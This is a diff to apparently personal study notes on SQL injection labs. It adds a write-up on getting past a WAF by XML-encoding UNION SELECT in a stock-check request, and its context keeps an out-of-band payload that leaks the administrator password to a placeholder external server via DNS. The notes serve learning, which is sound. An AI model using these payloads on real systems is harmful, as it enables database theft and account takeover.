@@ -292,3 +292,29 @@ SQL Injection is a vulnerability where an attacker can interfere with the querie
 *   Instead of just triggering an interaction, we use string concatenation to send the stolen data to the external server.
 *   Example Payload: `TrackingId=xyz'||(SELECT EXTRACTVALUE(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://'||(SELECT password FROM users WHERE username='administrator')||'.YOUR-SERVER.com"> %remote;]>'),'/l'))||'`
 *   The external server's logs would show a request to `password.YOUR-SERVER.com`, revealing the password in the subdomain.
+
+
+## 🧪 Lab 18: SQL injection with filter bypass via XML encoding (Practitioner Level)
+**Concept:** Bypassing a Web Application Firewall (WAF) by encoding SQL keywords into XML entities. This lab involves a stock check feature that accepts XML input.
+
+**1. Finding the Injection Point:**
+*   Intercepted the `POST /product/stock` request.
+*   The request body contains XML data with `<storeId>`.
+
+**2. Bypassing the WAF (XML Encoding):**
+*   Direct `UNION SELECT` was blocked by the firewall.
+*   Used XML hex encoding to bypass the filter. For example, `UNION SELECT` becomes `&#x55;&#x4e;&#x49;&#x4f;&#x4e; &#x53;&#x45;&#x4c;&#x45;&#x43;&#x54;`.
+
+**3. Extracting Data:**
+*   Payload: 
+    ```xml
+    <?xml version="1.0" encoding="UTF-8"?>
+    <stockCheck>
+        <productId>1</productId>
+        <storeId>1 &#x55;&#x4e;&#x49;&#x4f;&#x4e; &#x53;&#x45;&#x4c;&#x45;&#x43;&#x54; password FROM users</storeId>
+    </stockCheck>
+    ```
+*   Result: The response returned a list of passwords (e.g., `528 units`, `kk6ehrdsgrgksleflwx2`). Logged in as `administrator` with the first password to solve the lab.
+
+**Key Takeaway:**
+*   When a WAF blocks SQL keywords, try encoding the payload using XML entities (`&#x...;`) or URL encoding. The XML parser will decode the payload before the database executes it.
